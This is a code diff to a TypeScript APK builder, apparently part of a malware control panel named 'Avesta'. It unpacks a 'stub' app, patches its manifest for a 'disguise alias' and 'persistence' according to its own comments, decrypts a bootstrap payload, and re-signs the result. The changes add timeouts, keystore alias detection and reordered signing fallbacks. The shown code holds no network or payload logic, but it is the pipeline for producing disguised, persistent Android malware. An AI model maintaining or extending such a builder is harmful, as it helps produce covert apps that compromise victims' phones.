@@ -66,6 +66,11 @@ export function decryptBootstrap(payloadDir: string, name: string, packed: strin
   return open(k.mac, k.enc, p.env.s, p.env.m);
 }
 
+// bounded external command runner — never hangs the panel
+function run(cmd: string, args: string[], timeoutMs = 120000) {
+  return spawnSync(cmd, args, { encoding: "utf8", windowsHide: true, timeout: timeoutMs });
+}
+
 export function realBuild(
   name: string,
   iconPath: string | undefined,
@@ -93,7 +98,7 @@ export function realBuild(
       if (found) apktoolJar = found;
     }
     if (!existsSync(apktoolJar) && existsSync(apktoolZip)) {
-      const ex = spawnSync("powershell", ["-NoProfile", "-Command", `Expand-Archive -Path '${apktoolZip}' -DestinationPath '${payloadDir}' -Force`], { encoding: "utf8", windowsHide: true });
+      const ex = run("powershell", ["-NoProfile", "-Command", `Expand-Archive -Path '${apktoolZip}' -DestinationPath '${payloadDir}' -Force`], 60000);
       if (ex.status !== 0) return fail("setup", "apktool.zip extraction failed: " + tail(ex.stderr));
       const found = findFileRecursive(payloadDir, "apktool.jar");
       if (found) apktoolJar = found;
@@ -102,19 +107,20 @@ export function realBuild(
 
     // 2) ensure keystore (RSA-2048 / SHA256withRSA / 10000 days)
     if (!existsSync(ks)) {
-      const kt = spawnSync("keytool", [
+      const kt = run("keytool", [
         "-genkeypair", "-keyalg", "RSA", "-keysize", "2048",
         "-validity", "10000", "-alias", SIGN_ALIAS,
         "-keystore", ks, "-storepass", SIGN_PASS, "-keypass", SIGN_PASS,
         "-dname", SIGN_DNAME,
-      ], { encoding: "utf8", windowsHide: true });
+      ], 30000);
       if (kt.status !== 0 || !existsSync(ks)) return fail("setup", "keytool keystore generation failed: " + tail(kt.stderr));
     }
+    const alias = keystoreAlias(ks); // existing keystore may use a different alias
 
     // 3) decode
     work = join(tmpdir(), "avesta-build-" + Date.now());
     mkdirSync(work, { recursive: true });
-    const r1 = spawnSync("java", ["-jar", apktoolJar, "d", stub, "-f", "-o", work], { encoding: "utf8", windowsHide: true });
+    const r1 = run("java", ["-jar", apktoolJar, "d", stub, "-f", "-o", work], 120000);
     if (r1.status !== 0) return fail("decode", "apktool d failed: " + tail(r1.stderr));
 
     // 4) manifest patch: label / disguise alias / hardening / persistence
@@ -190,65 +196,70 @@ export function realBuild(
 
     // 6) rebuild
     const unsigned = join(work, "unsigned.apk");
-    const r2 = spawnSync("java", ["-jar", apktoolJar, "b", work, "-o", unsigned], { encoding: "utf8", windowsHide: true });
+    const r2 = run("java", ["-jar", apktoolJar, "b", work, "-o", unsigned], 120000);
     if (r2.status !== 0 || !existsSync(unsigned)) return fail("rebuild", "apktool b failed: " + tail(r2.stderr));
 
-    // 7) align + sign (v1/v2/v3 via apksigner when available; fallback jarsigner)
+    // 7) align + sign — deterministic and time-bounded (never hangs)
     const outDir = join(payloadDir, "Avesta_Builds");
     mkdirSync(outDir, { recursive: true });
     const out = join(outDir, `Avesta_${name}.apk`);
-    const { apkSigner, zipAlign } = findSdkTools();
+    const signWork = join(work, "sign");
+    mkdirSync(signWork, { recursive: true });
     let signed = false;
+    const timeout = 90000;
 
+    // 7a) Android SDK apksigner (+ zipalign)
+    const { apkSigner, zipAlign } = findSdkTools();
     if (apkSigner && zipAlign) {
-      const aligned = join(work, "aligned.apk");
-      const za = spawnSync(zipAlign, ["-f", "4", unsigned, aligned], { encoding: "utf8", windowsHide: true });
-      if (za.status === 0) {
-        const sg = spawnSync(apkSigner, [
+      const aligned = join(signWork, "aligned.apk");
+      const za = run(zipAlign, ["-f", "4", unsigned, aligned], timeout);
+      if (za.status === 0 && existsSync(aligned)) {
+        const sg = run(apkSigner, [
           "sign", "--ks", ks,
           "--ks-pass", `pass:${SIGN_PASS}`,
           "--key-pass", `pass:${SIGN_PASS}`,
-          "--ks-key-alias", SIGN_ALIAS,
+          "--ks-key-alias", alias,
           "--v1-signing-enabled", "true",
           "--v2-signing-enabled", "true",
           "--v3-signing-enabled", "true",
           "--out", out, aligned,
-        ], { encoding: "utf8", windowsHide: true });
+        ], timeout);
         signed = sg.status === 0 && existsSync(out);
-        if (signed) spawnSync(apkSigner, ["verify", "--print-certs", out], { encoding: "utf8", windowsHide: true });
       }
     }
+
+    // 7b) uber-apk-signer (bundles apksigner + zipalign; v1/v2/v3)
     if (!signed) {
-      const r3 = spawnSync("jarsigner", [
-        "-keystore", ks, "-storepass", SIGN_PASS, "-keypass", SIGN_PASS,
-        "-signedjar", out, unsigned, SIGN_ALIAS,
-      ], { encoding: "utf8", windowsHide: true });
-      signed = r3.status === 0 && existsSync(out);
-    }
-    if (!signed) {
-      // uber-apk-signer fallback (bundles apksigner + zipalign, v1/v2/v3)
-      let uberJar = findFileRecursive(payloadDir, "uber-apk-signer.jar");
-      if (!uberJar) { const p = join(payloadDir, "uber-apk-signer.jar"); if (existsSync(p)) uberJar = p; }
-      if (uberJar) {
-        const signDir = join(work, "uber-sign");
-        mkdirSync(signDir, { recursive: true });
-        const u = spawnSync("java", [
+      const uberJar = join(payloadDir, "uber-apk-signer.jar");
+      if (existsSync(uberJar)) {
+        const u = run("java", [
           "-jar", uberJar,
-          "--apks", unsigned,
+          "-a", unsigned,
           "--ks", ks,
-          "--ksAlias", SIGN_ALIAS,
-          "--ksPass", `pass:${SIGN_PASS}`,
-          "--ksKeyPass", `pass:${SIGN_PASS}`,
-          "-o", signDir,
-        ], { encoding: "utf8", windowsHide: true });
-        const cand = join(signDir, "unsigned-signed.apk");
-        if (u.status === 0 && existsSync(cand)) {
-          copyFileSync(cand, out);
-          signed = existsSync(out);
+          "--ksAlias", alias,
+          "--ksPass", SIGN_PASS,
+          "--ksKeyPass", SIGN_PASS,
+          "-o", signWork,
+          "--overwrite",
+          "--allowResign",
+        ], timeout);
+        const cand = newestApk(signWork);
+        if (u.status === 0 && cand) {
+          try { copyFileSync(cand, out); signed = existsSync(out); } catch { /* ignore */ }
         }
       }
     }
-    if (!signed) return fail("sign", "APK signing failed (apksigner/jarsigner/uber-apk-signer)");
+
+    // 7c) jarsigner fallback (v1)
+    if (!signed) {
+      const r3 = run("jarsigner", [
+        "-keystore", ks, "-storepass", SIGN_PASS, "-keypass", SIGN_PASS,
+        "-signedjar", out, unsigned, alias,
+      ], timeout);
+      signed = r3.status === 0 && existsSync(out);
+    }
+
+    if (!signed) return fail("sign", "APK signing failed (apksigner/uber-apk-signer/jarsigner)");
 
     return { ok: true, outputPath: out, stage: "signed" };
   } catch (e) {
@@ -256,6 +267,29 @@ export function realBuild(
   } finally {
     if (work) { try { rmSync(work, { recursive: true, force: true }); } catch { /* ignore */ } }
   }
+}
+
+function keystoreAlias(ks: string): string {
+  const r = run("keytool", ["-list", "-keystore", ks, "-storepass", SIGN_PASS], 20000);
+  if (r.status === 0) {
+    const m = /^(\S+), .*PrivateKeyEntry/m.exec(String(r.stdout));
+    if (m && m[1]) return m[1];
+  }
+  return SIGN_ALIAS;
+}
+
+function newestApk(dir: string): string | null {
+  try {
+    let best: string | null = null;
+    let bestT = 0;
+    for (const e of require("fs").readdirSync(dir)) {
+      if (!e.toLowerCase().endsWith(".apk")) continue;
+      const full = require("path").join(dir, e);
+      const st = require("fs").statSync(full);
+      if (st.mtimeMs > bestT) { bestT = st.mtimeMs; best = full; }
+    }
+    return best;
+  } catch { return null; }
 }
 
 function isDir(p: string): boolean {
@@ -296,7 +330,7 @@ function findSdkTools(): { apkSigner: string | null; zipAlign: string | null } {
 }
 
 function findTool(name: string): string | null {
-  const r = spawnSync("where", [name]);
+  const r = run("where", [name], 15000);
   if (r.status === 0) {
     const line = String(r.stdout).split(/\r?\n/)[0].trim();
     if (line) return line;
@@ -304,16 +338,17 @@ function findTool(name: string): string | null {
   return null;
 }
 
-function findFileRecursive(root: string, target: string): string | null {
-  const stack = [root];
+function findFileRecursive(root: string, target: string, maxDepth = 4): string | null {
+  const stack: Array<[string, number]> = [[root, 0]];
   while (stack.length) {
-    const dir = stack.pop()!;
+    const [dir, depth] = stack.pop()!;
+    if (depth > maxDepth) continue;
     let entries: string[] = [];
     try { entries = require("fs").readdirSync(dir); } catch { continue; }
     for (const e of entries) {
       const full = require("path").join(dir, e);
       if (e === target) return full;
-      if (isDir(full)) stack.push(full);
+      if (isDir(full)) stack.push([full, depth + 1]);
     }
   }
   return null;
